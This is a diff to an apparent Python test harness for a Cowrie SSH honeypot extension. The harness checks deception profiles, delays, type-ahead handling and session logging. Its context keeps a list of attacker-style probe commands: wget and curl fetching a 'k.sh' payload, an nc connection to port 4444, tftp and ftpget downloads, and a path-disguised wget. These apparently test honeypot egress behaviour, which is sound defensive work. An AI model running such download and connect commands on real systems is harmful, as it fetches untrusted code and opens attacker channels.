@@ -55,6 +55,8 @@ EXTENSION_VERSION = "cdp-cowrie-ext-v3"
 PROFILES = ("SAFE_BASELINE", "PROFILE_A", "PROFILE_B", "PROFILE_C", "PROFILE_D", "PROFILE_E", "PROFILE_F", "PROFILE_G")
 ACTION_FOR = {p: i + 1 for i, p in enumerate(PROFILES)}
 DELAY_MIN_MS, DELAY_MAX_MS, DELAY_CAP_MS = 500, 2000, 3000
+TIMED_PROBES = 3                                         # PROFILE_C timing echoes, before and after the apply
+RUN_MARKER = re.compile(r"echo __CDP_[0-9a-f]{10}__")   # the line SshSession.run types after each command
 TRANSFER_EVENTS = ("cowrie.session.file_download", "cowrie.session.file_upload", "cowrie.direct-tcpip.request")
 NET_BATTERY = ("wget http://203.0.113.21/k.sh", "curl -s http://198.51.100.22/k", "nc -w 1 192.0.2.23 4444",
                "tftp -g -r k 192.0.2.24", "ftpget 192.0.2.25 k k", "/usr/bin/../bin/wget http://203.0.113.26/k")
@@ -111,6 +113,17 @@ def cdp_events(events, eventid=None):
             and (eventid is None or e.get("eventid") == eventid)]
 
 
+def typed_ahead_markers_after_apply(events: list, profile: str) -> list:
+    """The marker lines (``echo __CDP_<10 hex>__``, typed right after each probe) that Cowrie ran as commands after
+    ``profile`` was applied. Under PROFILE_C they are typed while the probe waits for its delay."""
+    applied_at = next((i for i, e in enumerate(events) if e.get("eventid") == "cdp.deception.profile_applied"
+                       and e.get("profile") == profile), None)
+    if applied_at is None:
+        return []
+    return [e.get("input") for e in events[applied_at + 1:] if e.get("eventid") == "cowrie.command.input"
+            and RUN_MARKER.fullmatch(str(e.get("input", "")))]
+
+
 def common_checks(chk: Checks, profile: str, sid: str, applied: dict, events: list) -> None:
     p = profile
     chk.add(f"{p}.readback", f"{p}: the apply answered 200 and the read-back shows {p}",
@@ -164,8 +177,12 @@ def evaluate_profile(profile: str, sid: str, before: dict, after: dict, applied:
         positive = [d for d in delays if isinstance(d, int) and d > 0]
         chk.add(f"{p}.bounds", f"every delay is within [{DELAY_MIN_MS}, {DELAY_MAX_MS}] ms (cap {DELAY_CAP_MS})",
                 bool(positive) and all(DELAY_MIN_MS <= d <= DELAY_MAX_MS for d in positive), delays=delays)
-        chk.add(f"{p}.count", "one delay per command after the apply (each probe line runs two commands)",
-                len(positive) >= len(PROBES[p]))
+        expected = 2 * len(PROBES[p]) + TIMED_PROBES
+        chk.add(f"{p}.count", f"one delay per command after the apply: each probe, the marker line typed after it, "
+                f"and the {TIMED_PROBES} timed echoes ({expected})", len(positive) >= expected, count=len(positive))
+        markers = typed_ahead_markers_after_apply(events, p)
+        chk.add(f"{p}.typeahead", "every line typed during a delay is kept and run as a command, as stock Cowrie "
+                "queues it (OT-09 run 1, D-242)", len(markers) >= len(PROBES[p]), markers=len(markers))
         tb, ta = timings.get("before", []), timings.get("after", [])
         chk.add(f"{p}.observed", "each answer takes longer after the apply than before",
                 bool(tb) and bool(ta) and min(ta) >= 0.5 and min(ta) > max(tb), before_s=tb, after_s=ta)
@@ -293,6 +310,28 @@ def output_line_pattern(text: str):
     return re.compile(rb"\n(?:\x1b\[[0-9;?]*[hl])*" + re.escape(text.encode()) + rb"\r?\n")
 
 
+def run_done_pattern(marker: str):
+    """The end of one ``SshSession.run``: the marker's own OUTPUT line followed by a prompt. The echo of the typed
+    marker command (``echo <marker>``) never matches, so a marker line that Cowrie echoed but never ran (OT-09 run 1)
+    makes ``run`` time out instead of returning a truncated transcript."""
+    return re.compile(rb"\n(?:\x1b\[[0-9;?]*[hl])*" + re.escape(marker.encode()) + rb"\r?\n.*?[#$] $", re.S)
+
+
+def parse_run_output(raw: bytes, command: str, marker: str) -> str:
+    """The output of ``command`` in the raw stream of one ``SshSession.run``: the lines after the echoed command up
+    to the marker's output line, without the echo of the marker command. That echo sits after the prompt when the
+    command had already finished, or before the command's output when the marker was typed during a delay
+    (PROFILE_C), as a real terminal echoes type-ahead."""
+    text = re.sub(r"\x1b\[[0-9;?]*[hl]", "", raw.decode("utf-8", "replace")).replace("\r\n", "\n").replace("\r", "")
+    lines = text.split("\n")
+    start = next((i for i, ln in enumerate(lines) if ln.rstrip().endswith(command.strip())), -1)
+    end = next((i for i, ln in enumerate(lines) if i > start and ln.strip() == marker), None)
+    if end is None:
+        raise ValueError(f"the output line of {marker} is not in the transcript")
+    keep = [ln for ln in lines[start + 1:end] if not ln.rstrip().endswith(f"echo {marker}")]
+    return "\n".join(keep).strip("\n")
+
+
 class SshSession:
     """A pty-driven OpenSSH client session against Cowrie (password authentication)."""
     PROMPT = re.compile(rb"[#$] $")
@@ -338,13 +377,9 @@ class SshSession:
     def run(self, command: str, timeout: float = 30.0) -> str:
         marker = f"__CDP_{uuid.uuid4().hex[:10]}__"
         self.send(command + "\n")
-        self.send(f"echo {marker}\n")
-        raw = self.expect(re.compile(re.escape(marker.encode()) + rb"\r?\n.*?[#$] $", re.S), timeout)
-        text = re.sub(r"\x1b\[[0-9;?]*[hl]", "", raw.decode("utf-8", "replace")).replace("\r\n", "\n").replace("\r", "")
-        lines = text.split("\n")
-        start = next((i for i, ln in enumerate(lines) if ln.rstrip().endswith(command.strip())), -1)
-        end = next(i for i, ln in enumerate(lines) if ln.rstrip().endswith(f"echo {marker}"))
-        return "\n".join(lines[start + 1:end]).strip("\n")
+        self.send(f"echo {marker}\n")                    # typed ahead, like a fast typist or a paste
+        raw = self.expect(run_done_pattern(marker), timeout)
+        return parse_run_output(raw, command, marker)
 
     def timed(self, command: str, expect_text: str, timeout: float = 15.0) -> float:
         """Seconds from sending ``command`` until ``expect_text`` appears on its own line."""
@@ -487,9 +522,13 @@ def log_events(sid: str) -> list:
 
 def open_session(user, password):
     s = SshSession(user, password)
-    marker = f"CDP-ID-{uuid.uuid4().hex[:12]}"
-    s.run(f"echo {marker}")
-    return s, find_session_id(marker)
+    try:
+        marker = f"CDP-ID-{uuid.uuid4().hex[:12]}"
+        s.run(f"echo {marker}")
+        return s, find_session_id(marker)
+    except Exception:
+        s.close()
+        raise
 
 
 def save(section: str, checks_list: list, raw: dict, extra: dict | None = None) -> int:
@@ -541,24 +580,33 @@ def cmd_vm_actions(args) -> int:
             chk.add(f"{profile}.applicable", f"{profile} is applicable in the extension's health", False)
             results.append(chk)
             continue
-        s, sid = open_session(user, password)
+        s = None
         try:
+            s, sid = open_session(user, password)
             before, after, timings = {}, {}, {"before": [], "after": []}
             for cmd in PROBES[profile]:
                 before[cmd] = s.run(cmd)
             if profile == "PROFILE_C":
-                timings["before"] = [s.timed(f"echo cdp-t{i}", f"cdp-t{i}") for i in range(3)]
+                timings["before"] = [s.timed(f"echo cdp-t{i}", f"cdp-t{i}") for i in range(TIMED_PROBES)]
             applied = ext.apply(sid, profile)
             for cmd in PROBES[profile]:
                 after[cmd] = s.run(cmd)
             if profile == "PROFILE_C":
-                timings["after"] = [s.timed(f"echo cdp-u{i}", f"cdp-u{i}") for i in range(3)]
+                timings["after"] = [s.timed(f"echo cdp-u{i}", f"cdp-u{i}") for i in range(TIMED_PROBES)]
             if profile == "PROFILE_E":
                 after["__ssh_lure__"] = s.dialogue("ssh admin@db-prod-01", 3, b"Permission denied (publickey,password)")
             time.sleep(1.0)                                    # let Cowrie's JSONL writer flush
             events = log_events(sid)
+        except (TimeoutError, OSError, ValueError) as e:       # one stuck profile must not lose the others' results
+            error = f"{type(e).__name__}: {e}"[:300]
+            chk = Checks(profile)
+            chk.add(f"{profile}.driver", f"{profile}: the scripted session ran to the end ({error})", False)
+            results.append(chk)
+            raw[profile] = {"error": error}
+            continue
         finally:
-            s.close()
+            if s is not None:
+                s.close()
         raw[profile] = {"session": sid, "before": before, "after": after, "timings": timings, "applied": applied}
         results.append(evaluate_profile(profile, sid, before, after, applied, events, timings))
     return save("vm-actions", results, raw, {"extension_commit": health.get("extension_commit")})
@@ -566,7 +614,7 @@ def cmd_vm_actions(args) -> int:
 
 def cmd_isolation(args) -> int:
     ext = Extension(read_env())
-    require_extension(ext)
+    health = require_extension(ext)
     user, password = credentials()
     s1, sid1 = open_session(user, password)
     s2, sid2 = open_session(user, password)
@@ -585,7 +633,8 @@ def cmd_isolation(args) -> int:
         s1.close()
         s2.close()
     chk = evaluate_isolation(sid1, sid2, out1, out2, ev1, ev2)
-    return save("isolation", [chk], {"sessions": [sid1, sid2], "out1": out1, "out2": out2, "applied": applied})
+    return save("isolation", [chk], {"sessions": [sid1, sid2], "out1": out1, "out2": out2, "applied": applied},
+                {"extension_commit": health.get("extension_commit")})
 
 
 def cmd_egress(args) -> int:
